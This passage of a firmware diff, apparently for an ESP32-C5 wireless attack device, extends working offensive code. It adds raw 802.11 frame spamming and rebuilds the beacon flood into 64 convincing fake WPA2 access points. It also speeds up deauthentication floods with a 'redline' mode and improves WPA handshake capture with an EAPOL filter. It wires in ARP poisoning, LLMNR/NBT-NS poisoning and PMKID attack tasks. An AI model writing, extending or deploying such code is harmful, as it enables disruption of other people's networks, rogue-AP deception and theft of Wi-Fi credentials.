+    taskRegAdd("deauth", &deauthTaskHandle, &deauthStop, RES_PROMISCUOUS | RES_TX_INJECT);
     sendAck();
 }
 
@@ -1201,7 +1876,8 @@ static void handleWpsPixieStart(const uint8_t *p, uint8_t plen) {
     s_wps->apChannel = p[6];
     s_wpsStop = false;
 
-    xTaskCreate(wpsTaskFn, "wps", 16384, nullptr, 4, &s_wpsTask);
+    if (!taskCreate(wpsTaskFn, "wps", 16384, nullptr, 4, &s_wpsTask)) return;
+    taskRegAdd("wps", &s_wpsTask, &s_wpsStop, RES_PROMISCUOUS | RES_TX_INJECT);
     sendAck();
 }
 
@@ -1267,7 +1943,8 @@ static void handleNetcutStart(const uint8_t *p, uint8_t plen) {
     memcpy(_ncTarget, p,   4);
     memcpy(_ncGw,     p+4, 4);
     _ncStop = false; netcutActive = true;
-    xTaskCreate(netcutTaskFn, "netcut", 4096, nullptr, 3, &netcutTaskHandle);
+    if (!taskCreate(netcutTaskFn, "netcut", 4096, nullptr, 3, &netcutTaskHandle)) return;
+    taskRegAdd("netcut", &netcutTaskHandle, &_ncStop, RES_WIFI_CONNECT | RES_TX_INJECT);
     sendAck();
 }
 static void handleNetcutStop() {
@@ -1333,7 +2010,8 @@ static void responderTaskFn(void *) {
 
 static void handleResponderStart(const uint8_t *p, uint8_t plen) {
     _respStop = false; responderActive = true;
-    xTaskCreate(responderTaskFn, "responder", 6144, nullptr, 3, &responderTaskHandle);
+    if (!taskCreate(responderTaskFn, "responder", 6144, nullptr, 3, &responderTaskHandle)) return;
+    taskRegAdd("responder", &responderTaskHandle, &_respStop, RES_WIFI_CONNECT);
     sendAck();
 }
 static void handleResponderStop() {
@@ -1398,7 +2076,8 @@ static void socksServerTask(void *) {
 static void handleSocksStart(const uint8_t *p, uint8_t plen) {
     _socksPort = plen>=2 ? ((uint16_t)p[0]<<8)|p[1] : 1080;
     _socksStop = false; socksActive = true;
-    xTaskCreate(socksServerTask,"socks",8192,nullptr,3,&socksTaskHandle);
+    if (!taskCreate(socksServerTask, "socks", 8192, nullptr, 3, &socksTaskHandle)) return;
+    taskRegAdd("socks", &socksTaskHandle, &_socksStop, RES_WIFI_CONNECT);
     sendAck();
 }
 static void handleSocksStop() {
@@ -1616,7 +2295,8 @@ static void handleJamDetectStart(const uint8_t *p, uint8_t plen) {
 
     jamActive    = true;
     s_jamStop    = false;
-    xTaskCreate(jamTaskFn, "jam", 2048, nullptr, 3, &s_jamTaskHandle);
+    if (!taskCreate(jamTaskFn, "jam", 2048, nullptr, 3, &s_jamTaskHandle)) return;
+    taskRegAdd("jam", &s_jamTaskHandle, &s_jamStop, RES_TX_INJECT);
     sendAck();
     LOG_printf(C_YELLOW "[jam] started ch=%d\n", s_jamChannel);
 }
@@ -1694,10 +2374,8 @@ static void deauthFloodTaskFn(void *arg) {
     // Step 2: round-robin deauth all APs
     // Perf mode controls burst size and dwell time:
     //   eco    — burst=4,  dwell=80ms  (cool, effective for few APs)
-    //   normal — burst=8,  dwell=50ms  (balanced default)
-    //   turbo  — burst=16, dwell=20ms  (max fps, runs hot)
-    const uint8_t  df_burst    = k_deauthPerf[s_deauthPerfMode].burst;
-    const uint16_t df_dwell_ms = k_deauthPerf[s_deauthPerfMode].dwell_ms;
+    //   normal  — burst=8,  dwell=50ms  (balanced default)
+    //   redline — burst=32, dwell=15ms  (max fps, thermal throttle active)
     static uint16_t seq = 0;
     int txOk = 0, txFail = 0;
     uint32_t fpsOk = 0, fpsFail = 0;
@@ -1725,6 +2403,9 @@ static void deauthFloodTaskFn(void *arg) {
                 lastCh = ch;
             }
 
+            // Live-read perf mode so deauthperf changes take effect immediately
+            uint8_t  df_burst    = k_deauthPerf[s_deauthPerfMode].burst;
+            uint16_t df_dwell_ms = k_deauthPerf[s_deauthPerfMode].dwell_ms;
             // Dwell on this channel for df_dwell_ms, sending bursts repeatedly
             // This gives clients enough time to receive and process deauth frames
             memcpy(deauthFloodFrame + 10, aps[i].bssid, 6);
@@ -1753,9 +2434,11 @@ static void deauthFloodTaskFn(void *arg) {
         unsigned long now = millis();
         if (now - fpsTs >= 1000) {
             uint32_t avgHop = hopCnt > 0 ? (uint32_t)(hopUs / hopCnt) : 0;
-            LOG_printf(C_CYAN "[df] fps=%lu fail/s=%lu hops/s=%lu avg_hop=%luus aps=%d ok=%d" C_RESET "\n",
+            float temp = c5_read_temp();
+            thermalThrottle(temp);
+            LOG_printf(C_CYAN "[df] fps=%lu fail/s=%lu hops/s=%lu avg_hop=%luus aps=%d ok=%d temp=%.1fC" C_RESET "\n",
                 (unsigned long)fpsOk, (unsigned long)fpsFail,
-                (unsigned long)hopCnt, (unsigned long)avgHop, apCount, txOk);
+                (unsigned long)hopCnt, (unsigned long)avgHop, apCount, txOk, temp);
             fpsOk = fpsFail = hopCnt = 0; hopUs = 0;
             fpsTs = now;
         }
@@ -1776,9 +2459,6 @@ static void deauthFloodSelectTaskFn(void *a) {
     DeauthFloodAP *aps = dfarg->aps;
     int apCount = dfarg->count;
     vPortFree(dfarg);
-
-    const uint8_t  df_burst    = k_deauthPerf[s_deauthPerfMode].burst;
-    const uint16_t df_dwell_ms = k_deauthPerf[s_deauthPerfMode].dwell_ms;
 
     static uint16_t seq = 0;
     int txOk = 0, txFail = 0;
@@ -1811,6 +2491,9 @@ static void deauthFloodSelectTaskFn(void *a) {
             memcpy(deauthFloodFrame + 16, aps[i].bssid, 6);
             memset(deauthFloodFrame + 4, 0xFF, 6);
 
+            // Live-read perf mode so deauthperf changes take effect immediately
+            uint8_t  df_burst    = k_deauthPerf[s_deauthPerfMode].burst;
+            uint16_t df_dwell_ms = k_deauthPerf[s_deauthPerfMode].dwell_ms;
             unsigned long dwellEnd = millis() + df_dwell_ms;
             while (millis() < dwellEnd && !_dfStop) {
                 for (int b = 0; b < df_burst && millis() < dwellEnd && !_dfStop; b++) {
@@ -1832,9 +2515,11 @@ static void deauthFloodSelectTaskFn(void *a) {
         unsigned long now = millis();
         if (now - fpsTs >= 1000) {
             uint32_t avgHop = hopCnt > 0 ? (uint32_t)(hopUs / hopCnt) : 0;
-            LOG_printf(C_CYAN "[df-sel] fps=%lu fail/s=%lu hops/s=%lu avg_hop=%luus aps=%d ok=%d" C_RESET "\n",
+            float temp = c5_read_temp();
+            thermalThrottle(temp);
+            LOG_printf(C_CYAN "[df-sel] fps=%lu fail/s=%lu hops/s=%lu avg_hop=%luus aps=%d ok=%d temp=%.1fC" C_RESET "\n",
                 (unsigned long)fpsOk, (unsigned long)fpsFail,
-                (unsigned long)hopCnt, (unsigned long)avgHop, apCount, txOk);
+                (unsigned long)hopCnt, (unsigned long)avgHop, apCount, txOk, temp);
             fpsOk = fpsFail = hopCnt = 0; hopUs = 0;
             fpsTs = now;
         }
@@ -1877,14 +2562,21 @@ static void handleDeauthFloodStart(const uint8_t *p, uint8_t plen) {
 
         _dfStop   = false;
         _dfActive = true;
-        xTaskCreate(deauthFloodSelectTaskFn, "dflood", 6144, arg, 5, &_dfTask);
+        if (xTaskCreate(deauthFloodSelectTaskFn, "dflood", 6144, arg, 5, &_dfTask) != pdPASS) {
+            vPortFree(apList); vPortFree(arg);
+            _dfActive = false;
+            sendNack(C5_ERR_BUSY); return;
+        }
 
     } else {
         uint8_t band = plen > 1 ? p[1] : 2;
         _dfStop   = false;
         _dfActive = true;
-        xTaskCreate(deauthFloodTaskFn, "dflood", 6144,
-                    (void*)(uintptr_t)band, 5, &_dfTask);
+        if (xTaskCreate(deauthFloodTaskFn, "dflood", 6144,
+                    (void*)(uintptr_t)band, 5, &_dfTask) != pdPASS) {
+            _dfActive = false;
+            sendNack(C5_ERR_BUSY); return;
+        }
     }
 
     sendAck();
@@ -1905,6 +2597,59 @@ static void handleDeauthFloodStop() {
 // payload: [channel][count_h][count_l][prefix_len][prefix...]
 // count=0 = infinite
 // =====================================================================
+// Frame Spam — inject any custom raw 802.11 frame repeatedly
+// =====================================================================
+#define FS_MAX_FRAME 250
+static volatile bool    s_fsStop     = false;
+static TaskHandle_t     s_fsTask     = nullptr;
+static uint8_t          s_fsFrame[FS_MAX_FRAME];
+static int              s_fsFrameLen = 0;
+static uint32_t         s_fsRateMs   = 0;    // 0 = as fast as possible
+static uint32_t         s_fsCount    = 0;    // 0 = infinite
+
+static void fsTaskFn(void *) {
+    uint32_t sent = 0;
+    uint32_t rateMs   = s_fsRateMs;
+    uint32_t maxCount = s_fsCount;
+    int      flen     = s_fsFrameLen;
+    uint8_t  frame[FS_MAX_FRAME];
+    memcpy(frame, s_fsFrame, flen);
+
+    LOG_printf(C_MAGENTA "[fs] started: %dB frame, rate=%lums, count=%lu\n" C_RESET,
+        flen, (unsigned long)rateMs, (unsigned long)maxCount);
+
+    uint32_t fpsOk = 0, fpsFail = 0;
+    unsigned long fpsTs = millis();
+
+    while (!s_fsStop) {
+        esp_err_t e = esp_wifi_80211_tx(WIFI_IF_STA, frame, flen, false);
+        if (e == ESP_OK) { sent++; fpsOk++; }
+        else {
+            fpsFail++;
+            if (e == ESP_ERR_NO_MEM) esp_rom_delay_us(500);
+        }
+
+        if (maxCount > 0 && sent >= maxCount) break;
+
+        unsigned long now = millis();
+        if (now - fpsTs >= 2000) {
+            LOG_printf(C_CYAN "[fs] sent=%lu fps=%lu fail=%lu\n" C_RESET,
+                (unsigned long)sent, (unsigned long)(fpsOk/2), (unsigned long)fpsFail);
+            fpsOk = fpsFail = 0;
+            fpsTs = now;
+        }
+
+        if (rateMs > 0) vTaskDelay(pdMS_TO_TICKS(rateMs));
+        else            taskYIELD();
+    }
+
+    LOG_printf(C_YELLOW "[fs] stopped, sent=%lu\n" C_RESET, (unsigned long)sent);
+    taskRegRemove("framespam");
+    s_fsTask = nullptr;
+    vTaskDelete(nullptr);
+}
+
+// =====================================================================
 static volatile bool     _beaconStop  = false;
 static TaskHandle_t      _beaconTask  = nullptr;
 static bool              _beaconActive = false;
@@ -1917,57 +2662,100 @@ struct BeaconFloodCfg {
 };
 static BeaconFloodCfg _beaconCfg;
 
-// Build an 802.11 beacon frame with given SSID and random BSSID
+// Build a proper 802.11 beacon frame that modern clients accept.
+// Includes: RSN IE (WPA2-PSK/CCMP), HT Capabilities, Extended Rates, Country IE.
 static uint16_t buildBeaconFrame(uint8_t *buf, const uint8_t *bssid,
                                   const char *ssid, uint8_t ssid_len,
                                   uint8_t channel) {
     uint8_t *p = buf;
-    // Frame Control: Management, Beacon (0x80)
-    *p++ = 0x80; *p++ = 0x00;
-    // Duration
-    *p++ = 0x00; *p++ = 0x00;
-    // Destination: broadcast
-    memset(p, 0xFF, 6); p += 6;
-    // Source = BSSID
-    memcpy(p, bssid, 6); p += 6;
-    // BSSID
-    memcpy(p, bssid, 6); p += 6;
-    // Sequence number (random)
-    uint16_t seq = (esp_random() & 0xFFF0);
-    *p++ = seq & 0xFF; *p++ = (seq >> 8) & 0xFF;
-    // Timestamp (8 bytes)
+
+    // 802.11 MAC header
+    *p++ = 0x80; *p++ = 0x00;             // Frame Control: Beacon
+    *p++ = 0x00; *p++ = 0x00;             // Duration
+    memset(p, 0xFF, 6); p += 6;           // DA: broadcast
+    memcpy(p, bssid, 6); p += 6;          // SA
+    memcpy(p, bssid, 6); p += 6;          // BSSID
+    uint16_t seq = (uint16_t)(esp_random() & 0xFFF0);
+    *p++ = seq & 0xFF; *p++ = (seq >> 8); // Seq ctrl
+
+    // Fixed fields (12 bytes)
     uint64_t ts = esp_timer_get_time();
-    memcpy(p, &ts, 8); p += 8;
-    // Beacon interval: 100 TU = 0x6400
-    *p++ = 0x64; *p++ = 0x00;
-    // Capability info: ESS, short preamble
-    *p++ = 0x01; *p++ = 0x04;
-    // SSID element
+    memcpy(p, &ts, 8); p += 8;            // Timestamp
+    *p++ = 0x64; *p++ = 0x00;             // Beacon interval: 100 TU
+    *p++ = 0x11; *p++ = 0x04;             // Capability: ESS + Short Preamble + Short Slot
+
+    // IE: SSID
     *p++ = 0x00; *p++ = ssid_len;
     memcpy(p, ssid, ssid_len); p += ssid_len;
-    // Supported rates: 1,2,5.5,11 Mbps
+
+    // IE: Supported Rates (8 rates: 1,2,5.5,11,6,9,12,18 Mbps)
     *p++ = 0x01; *p++ = 0x08;
-    *p++ = 0x82; *p++ = 0x84; *p++ = 0x8B; *p++ = 0x96;
-    *p++ = 0x24; *p++ = 0x30; *p++ = 0x48; *p++ = 0x6C;
-    // DS Parameter Set (channel)
+    *p++ = 0x82; *p++ = 0x84; *p++ = 0x8B; *p++ = 0x96; // 1,2,5.5,11 (basic)
+    *p++ = 0x0C; *p++ = 0x12; *p++ = 0x18; *p++ = 0x24; // 6,9,12,18
+
+    // IE: DS Parameter Set
     *p++ = 0x03; *p++ = 0x01; *p++ = channel;
-    // Traffic Indication Map (minimal)
+
+    // IE: TIM (Traffic Indication Map)
     *p++ = 0x05; *p++ = 0x04;
     *p++ = 0x00; *p++ = 0x01; *p++ = 0x00; *p++ = 0x00;
+
+    // IE: Country (US, 2.4GHz)
+    *p++ = 0x07; *p++ = 0x06;
+    *p++ = 'U'; *p++ = 'S'; *p++ = ' ';  // country code
+    *p++ = 0x01; *p++ = 0x0D; *p++ = 0x14; // ch1-13, max 20dBm
+
+    // IE: Extended Supported Rates (24,36,48,54 Mbps)
+    *p++ = 0x32; *p++ = 0x04;
+    *p++ = 0x30; *p++ = 0x48; *p++ = 0x60; *p++ = 0x6C;
+
+    // IE: HT Capabilities (marks as 802.11n capable — required by modern scanners)
+    *p++ = 0x2D; *p++ = 0x1A;             // ID=45, len=26
+    *p++ = 0xEF; *p++ = 0x09;             // HT Capability Info
+    *p++ = 0x1B;                           // A-MPDU params
+    // MCS set (16 bytes)
+    *p++ = 0xFF; *p++ = 0xFF; *p++ = 0x00; *p++ = 0x00;
+    *p++ = 0x00; *p++ = 0x00; *p++ = 0x00; *p++ = 0x00;
+    *p++ = 0x00; *p++ = 0x00; *p++ = 0x2C; *p++ = 0x01;
+    *p++ = 0x00; *p++ = 0x00; *p++ = 0x00; *p++ = 0x00;
+    // HT Extended Capabilities + Transmit Beamforming + ASEL (7 bytes)
+    *p++ = 0x00; *p++ = 0x00;
+    *p++ = 0x00; *p++ = 0x00; *p++ = 0x00; *p++ = 0x00; *p++ = 0x00;
+
+    // IE: HT Operation
+    *p++ = 0x3D; *p++ = 0x16;             // ID=61, len=22
+    *p++ = channel;                         // primary channel
+    *p++ = 0x00;                            // secondary channel offset: none
+    *p++ = 0x00; *p++ = 0x00; *p++ = 0x00; // HT Operation Info
+    *p++ = 0x00; *p++ = 0x00;
+    // Basic MCS set (16 bytes)
+    *p++ = 0x00; *p++ = 0x00; *p++ = 0x00; *p++ = 0x00;
+    *p++ = 0x00; *p++ = 0x00; *p++ = 0x00; *p++ = 0x00;
+    *p++ = 0x00; *p++ = 0x00; *p++ = 0x00; *p++ = 0x00;
+    *p++ = 0x00; *p++ = 0x00; *p++ = 0x00; *p++ = 0x00;
+
+    // IE: RSN (WPA2-PSK/CCMP) — required for AP to appear as "secured" on scanners
+    *p++ = 0x30; *p++ = 0x14;             // ID=48, len=20
+    *p++ = 0x01; *p++ = 0x00;             // Version 1
+    *p++ = 0x00; *p++ = 0x0F; *p++ = 0xAC; *p++ = 0x04; // Group: CCMP
+    *p++ = 0x01; *p++ = 0x00;             // Pairwise count: 1
+    *p++ = 0x00; *p++ = 0x0F; *p++ = 0xAC; *p++ = 0x04; // Pairwise: CCMP
+    *p++ = 0x01; *p++ = 0x00;             // AKM count: 1
+    *p++ = 0x00; *p++ = 0x0F; *p++ = 0xAC; *p++ = 0x02; // AKM: PSK
+    *p++ = 0x00; *p++ = 0x00;             // RSN Capabilities
+
     return (uint16_t)(p - buf);
 }
 
 static void beaconFloodTaskFn(void *arg) {
     BeaconFloodCfg *cfg = (BeaconFloodCfg*)arg;
-    uint8_t  frame[128];
+    uint8_t  frame[256];  // larger frame for full beacon with RSN+HT IEs
     uint32_t sent = 0;
 
-    // Get MAC before enabling promiscuous (interface not available after)
-    uint8_t bssid[6];
-    WiFi.mode(WIFI_STA);
-    delay(20);
-    esp_wifi_get_mac(WIFI_IF_STA, bssid);
-    bssid[0] = 0x02; // locally administered
+    uint8_t mac_base[6];
+    WiFi.mode(WIFI_STA); delay(20);
+    esp_wifi_get_mac(WIFI_IF_STA, mac_base);
+    mac_base[0] = 0x02; // locally administered
 
     if (cfg->channel <= 14) esp_wifi_set_band(WIFI_BAND_2G);
     else                    esp_wifi_set_band(WIFI_BAND_5G);
@@ -1975,36 +2763,59 @@ static void beaconFloodTaskFn(void *arg) {
     esp_wifi_set_promiscuous(true);
     esp_wifi_set_channel(cfg->channel, WIFI_SECOND_CHAN_NONE);
 
-    while (!_beaconStop) {
-        // Random SSID = prefix + random 4-char suffix
-        char ssid[33];
+    // Pool of persistent fake APs.
+    // Beacon interval = 100 TU = 102.4ms. Each AP must be beaconed within this window.
+    // With 64 APs and 1.5ms slot: full rotation = 96ms < 102.4ms → all APs stay visible.
+    #define BEACON_POOL 64
+    struct FakeAP {
+        uint8_t bssid[6];
+        char    ssid[33];
         uint8_t ssid_len;
+    };
+    static FakeAP pool[BEACON_POOL];
+
+    for (int i = 0; i < BEACON_POOL; i++) {
+        // Unique BSSID: bytes 4-5 encode index directly — guaranteed unique
+        pool[i].bssid[0] = 0x02;
+        pool[i].bssid[1] = 0xAA;
+        pool[i].bssid[2] = 0xBB;
+        pool[i].bssid[3] = 0xCC;
+        pool[i].bssid[4] = (uint8_t)(i >> 8);    // high byte of index
+        pool[i].bssid[5] = (uint8_t)(i & 0xFF);  // low byte of index
+        // Unique SSID per AP
         if (cfg->prefix_len > 0) {
-            memcpy(ssid, cfg->prefix, cfg->prefix_len);
-            uint32_t r = esp_random();
-            ssid[cfg->prefix_len + 0] = '0' + (r & 0xF) % 10;
-            ssid[cfg->prefix_len + 1] = 'A' + (r >> 4) % 26;
-            ssid[cfg->prefix_len + 2] = '0' + (r >> 8) % 10;
-            ssid[cfg->prefix_len + 3] = 'A' + (r >> 12) % 26;
-            ssid_len = cfg->prefix_len + 4;
+            memcpy(pool[i].ssid, cfg->prefix, cfg->prefix_len);
+            snprintf(pool[i].ssid + cfg->prefix_len, 6, "%02d", i);
+            pool[i].ssid_len = cfg->prefix_len + 2;
         } else {
-            uint32_t r1 = esp_random(), r2 = esp_random();
-            snprintf(ssid, sizeof(ssid), "%08lX%08lX", (unsigned long)r1, (unsigned long)r2);
-            ssid_len = 16;
+            snprintf(pool[i].ssid, sizeof(pool[i].ssid), "FreeWiFi_%02d", i);
+            pool[i].ssid_len = (uint8_t)strlen(pool[i].ssid);
         }
+    }
 
-        // Random BSSID: increment last 3 bytes
-        bssid[3] = (uint8_t)(esp_random() >> 16);
-        bssid[4] = (uint8_t)(esp_random() >> 8);
-        bssid[5] = (uint8_t)(esp_random());
+    LOG_printf(C_MAGENTA "[beacon] started ch=%d %d APs (WPA2/HT) rotating every ~96ms\n",
+        cfg->channel, BEACON_POOL);
 
-        uint16_t flen = buildBeaconFrame(frame, bssid, ssid, ssid_len, cfg->channel);
+    int idx = 0;
+    while (!_beaconStop) {
+        FakeAP *ap = &pool[idx];
+        // Send once per AP — no burst needed with proper beacon frame
+        uint16_t flen = buildBeaconFrame(frame, ap->bssid, ap->ssid, ap->ssid_len, cfg->channel);
         esp_wifi_80211_tx(WIFI_IF_STA, frame, flen, false);
         sent++;
+        idx = (idx + 1) % BEACON_POOL;
+
+        if (sent % (BEACON_POOL * 10) == 0) {
+            float temp = c5_read_temp();
+            thermalThrottle(temp);
+            LOG_printf(C_CYAN "[beacon] sent=%lu temp=%.1fC\n" C_RESET,
+                (unsigned long)sent, temp);
+        }
 
         if (cfg->count > 0 && sent >= cfg->count) break;
 
-        delay(1); // ~1000 beacons/sec max
+        // 1.5ms per AP → 96ms full rotation (< 102.4ms beacon interval)
+        vTaskDelay(pdMS_TO_TICKS(1));
     }
 
     esp_wifi_set_promiscuous(false);
@@ -2032,7 +2843,8 @@ static void handleBeaconFloodStart(const uint8_t *p, uint8_t plen) {
 
     _beaconStop   = false;
     _beaconActive = true;
-    xTaskCreate(beaconFloodTaskFn, "beacon", 4096, &_beaconCfg, 4, &_beaconTask);
+    if (!taskCreate(beaconFloodTaskFn, "beacon", 4096, &_beaconCfg, 4, &_beaconTask)) return;
+    taskRegAdd("beacon", &_beaconTask, &_beaconStop, RES_TX_INJECT);
     sendAck();
     LOG_printf(C_MAGENTA "[beacon] started ch=%d count=%d prefix='%.*s'\n",
         _beaconCfg.channel, _beaconCfg.count,
@@ -2398,7 +3210,7 @@ static void handleApFinger(const uint8_t *p, uint8_t plen) {
     cfg->durMs   = plen > 1 ? (uint32_t)p[1] * 1000 : 15000;
     cfg->hopAll  = false;
     s_fpStop = false;
-    xTaskCreate(fpTaskFn, "fp", 6144, cfg, 3, &s_fpTask);
+    if (!taskCreate(fpTaskFn, "fp", 6144, cfg, 3, &s_fpTask)) return;
     sendAck();
 }
 
@@ -2410,7 +3222,7 @@ static void handleChScan(const uint8_t *p, uint8_t plen) {
     cfg->durMs   = plen > 0 ? (uint32_t)p[0] * 1000 : 30000;
     cfg->hopAll  = true;
     s_fpStop = false;
-    xTaskCreate(fpTaskFn, "fp", 6144, cfg, 3, &s_fpTask);
+    if (!taskCreate(fpTaskFn, "fp", 6144, cfg, 3, &s_fpTask)) return;
     sendAck();
 }
 
@@ -2489,6 +3301,7 @@ struct HsPkt {
 };
 static QueueHandle_t    s_hsQueue      = nullptr;
 static volatile bool    s_hsWorkerStop = false;
+static SemaphoreHandle_t s_hsWorkerDone = nullptr;  // given by worker before vTaskDelete
 
 // Find or create a session for this bssid+client pair
 static HSSession* hsFindSession(const uint8_t *bssid, const uint8_t *client) {
@@ -2740,6 +3553,27 @@ static void hsCb(void *buf, wifi_promiscuous_pkt_type_t type) {
     // Quick pre-filter: must be a Data frame
     if ((pkt->payload[0] & 0x0C) != 0x08) return;
 
+    // EAPOL pre-filter: scan for 0x88 0x8E within first 48 bytes after 802.11 header
+    // This avoids queuing non-EAPOL data (TCP/UDP/ARP) which would overflow the queue
+    // and cause M2 to be dropped on busy networks.
+    {
+        uint8_t subtype = (pkt->payload[0] >> 4) & 0x0F;
+        uint8_t hdrLen  = (subtype & 0x08) ? 26 : 24;
+        if (plen < (uint16_t)(hdrLen + 8)) return;
+        const uint8_t *pl = pkt->payload + hdrLen;
+        // LLC/SNAP path (most common): AA AA 03 xx xx xx 88 8E
+        bool isEapol = (pl[0] == 0xAA && pl[1] == 0xAA && pl[2] == 0x03 &&
+                        pl[6] == 0x88 && pl[7] == 0x8E);
+        // Fallback: scan first 20 bytes for 88 8E
+        if (!isEapol) {
+            uint16_t rem = plen - hdrLen;
+            for (int i = 0; i <= (int)rem - 2 && i < 20; i++) {
+                if (pl[i] == 0x88 && pl[i+1] == 0x8E) { isEapol = true; break; }
+            }
+        }
+        if (!isEapol) return;  // not EAPOL — skip entirely, don't waste queue slot
+    }
+
     HsPkt *item = (HsPkt*)pvPortMalloc(sizeof(HsPkt));
     if (!item) return;
 
@@ -2979,6 +3813,8 @@ static void hsWorkerFn(void *) {
     while (xQueueReceive(s_hsQueue, &leftover, 0) == pdTRUE) vPortFree(leftover);
     vQueueDelete(s_hsQueue);
     s_hsQueue = nullptr;
+    // Signal hsTaskFn that we are done — must be before vTaskDelete
+    if (s_hsWorkerDone) xSemaphoreGive(s_hsWorkerDone);
     vTaskDelete(nullptr);
 }
 
@@ -2992,6 +3828,9 @@ static void hsTaskFn(void *arg) {
     s_hsWorkerStop = false;
     memset(s_hsSessions, 0, sizeof(s_hsSessions));  // clear stale sessions
     s_hsEapolCh = 0;
+    // Semaphore for safe shutdown — worker gives it before vTaskDelete
+    if (s_hsWorkerDone) vSemaphoreDelete(s_hsWorkerDone);
+    s_hsWorkerDone = xSemaphoreCreateBinary();
     if (!s_hsQueue) {
         s_hsQueue = xQueueCreate(HS_QUEUE_LEN, sizeof(HsPkt*));
     } else {
@@ -3204,14 +4043,11 @@ static void hsTaskFn(void *arg) {
     esp_wifi_set_promiscuous(false);
     esp_wifi_set_band(WIFI_BAND_2G);
 
-    // Signal worker to stop — worker will drain, delete queue, then vTaskDelete itself
+    // Signal worker to stop — worker will drain, delete queue, give semaphore, then vTaskDelete
     s_hsWorkerStop = true;
-    if (s_hsWorkerTask) {
-        // Poll until worker task is gone (max 2s)
-        unsigned long tw = millis();
-        while (eTaskGetState(s_hsWorkerTask) != eDeleted && millis() - tw < 2000) {
-            vTaskDelay(pdMS_TO_TICKS(20));
-        }
+    if (s_hsWorkerTask && s_hsWorkerDone) {
+        // Wait for worker to signal completion (max 2s) — safe, no dangling handle dereference
+        xSemaphoreTake(s_hsWorkerDone, pdMS_TO_TICKS(2000));
         s_hsWorkerTask = nullptr;
     }
     // Queue already deleted by worker on exit — do NOT touch here
@@ -3237,7 +4073,8 @@ static void handleHandshakeStart(const uint8_t *p, uint8_t plen) {
     memset(s_hsSessions, 0, sizeof(s_hsSessions));
     s_hsStop = false;
 
-    xTaskCreate(hsTaskFn, "hs", 4096, (void*)(uintptr_t)durMs, 4, &s_hsTask);
+    if (!taskCreate(hsTaskFn, "hs", 4096, (void*)(uintptr_t)durMs, 4, &s_hsTask)) return;
+    taskRegAdd("handshake", &s_hsTask, &s_hsStop, RES_PROMISCUOUS | RES_TX_INJECT);
     sendAck();
 }
 
@@ -3433,7 +4270,8 @@ static void handlePmkidAttack(const uint8_t *p, uint8_t plen) {
     if (s_pmkidSsidLen>32) s_pmkidSsidLen=32;
     memcpy(s_pmkidSsid,p+8,s_pmkidSsidLen); s_pmkidSsid[s_pmkidSsidLen]=0;
     s_pmkidStop=false; s_pmkidGotM1=false; s_pmkidAuthDone=0; s_pmkidAssocDone=0; s_pmkidRsnLen=0;
-    xTaskCreate(pmkidTaskFn,"pmkid",8192,nullptr,4,&s_pmkidTask);
+    if (!taskCreate(pmkidTaskFn, "pmkid", 8192, nullptr, 4, &s_pmkidTask)) return;
+    taskRegAdd("pmkid", &s_pmkidTask, &s_pmkidStop, RES_PROMISCUOUS | RES_TX_INJECT);
     sendAck();
 }
 
@@ -3521,7 +4359,7 @@ static void handleSerialCmd(const String &line) {
         out->println("deauthstop");
         out->println("deauthflood [2.4G|5G|all]  — flood all APs on band");
         out->println("deauthfloodstop");
-        out->println("deauthperf [eco|normal|turbo]  — TX rate vs temp balance");
+        out->println("deauthperf [eco|normal|redline]  — TX rate / temperature tradeoff (redline: WARNING hot)");
         out->println("");
         out->println("=== Handshake / PMKID ===");
         out->println("handshake <bssid> <ch|all> [sec]  — capture WPA handshake");
@@ -3537,6 +4375,14 @@ static void handleSerialCmd(const String &line) {
         out->println("fpstop  — stop apfinger/chscan");
         out->println("probe [ch]  — sniff probe requests");
         out->println("probestop");
+        out->println("radar <bssid>  — continuous distance estimation every 5s");
+        out->println("radarstop");
+        out->println("");
+        out->println("=== WIDS ===");
+        out->println("wids       — start Wireless Intrusion Detection (passive, channel-hop)");
+        out->println("widsstop   — stop WIDS");
+        out->println("clientscan [sec=15]  — sniff all channels for client devices");
+        out->println("clientscanstop");
         out->println("radar <bssid> [sec=10]  — RSSI distance estimator");
         out->println("wpspixie <bssid> <ch>  — WPS info capture (E-Hash1/2, AuthKey; E-SNonce not yet decrypted)");
         out->println("wpsstop");
@@ -3553,50 +4399,103 @@ static void handleSerialCmd(const String &line) {
         out->println("karmastop");
         out->println("beacon <ch> [count] [prefix]  — fake beacon flood");
         out->println("beaconstop");
+        out->println("framespam <hex> [rate_ms=0] [count=0]  — spam any raw 802.11 frame");
+        out->println("framespamstop");
         out->println("");
         out->println("=== Network ===");
         out->println("netcut <target_ip> <gw_ip>  — ARP poison target");
         out->println("netcutstop");
-        out->println("socks [port]  — start SOCKS5 proxy (default 1080)");
+        out->println("socks [port]  — start SOCKS4 proxy (default 1080)");
         out->println("socksstop");
         out->println("responder  — NBT-NS/LLMNR/MDNS poisoner");
         out->println("responderstop");
         out->println("");
         out->println("=== System ===");
+        out->println("tasks      — list active tasks and their resources");
+        out->println("stopall    — stop all running tasks");
+        out->println("selftest   — run smoke tests");
+        out->println("macro set <cmds>  — save startup macro (\\n between commands)");
+        out->println("macro show|run|clear");
         out->println("txpower <dBm>  — set TX power");
         out->println("pmftest  — test PMF/802.11w detection");
         out->println("ping  — check C5 alive");
         out->println("reset  — reboot C5");
     }
     else if (line=="scan") {
-        out->println("Scanning...");
+        out->println("Scanning 2.4G + 5G...");
         esp_wifi_set_promiscuous(false);
         WiFi.mode(WIFI_STA);
         delay(100);
-        int n=WiFi.scanNetworks(false,true); if(n<=0){out->println("None");return;}
-        for(int i=0;i<n;i++) {
+
+        // Scan 2.4G
+        esp_wifi_set_band(WIFI_BAND_2G);
+        delay(50);
+        int n24 = WiFi.scanNetworks(false, true);
+        if (n24 < 0) n24 = 0;
+
+        // Collect 2.4G results before switching band
+        struct ScanAP {
+            char     ssid[33];
+            uint8_t  bssid[6];
+            int8_t   rssi;
+            uint8_t  ch;
+            uint8_t  enc;
+        };
+        ScanAP aps[64];
+        int total = 0;
+        for (int i = 0; i < n24 && total < 64; i++) {
             uint8_t *b = WiFi.BSSID(i);
-            String enc;
-            switch(WiFi.encryptionType(i)) {
+            if (!b) continue;
+            strncpy(aps[total].ssid, WiFi.SSID(i).c_str(), 32); aps[total].ssid[32]=0;
+            memcpy(aps[total].bssid, b, 6);
+            aps[total].rssi = WiFi.RSSI(i);
+            aps[total].ch   = WiFi.channel(i);
+            aps[total].enc  = (uint8_t)WiFi.encryptionType(i);
+            total++;
+        }
+        WiFi.scanDelete();
+
+        // Scan 5G
+        esp_wifi_set_band(WIFI_BAND_5G);
+        delay(50);
+        int n5 = WiFi.scanNetworks(false, true);
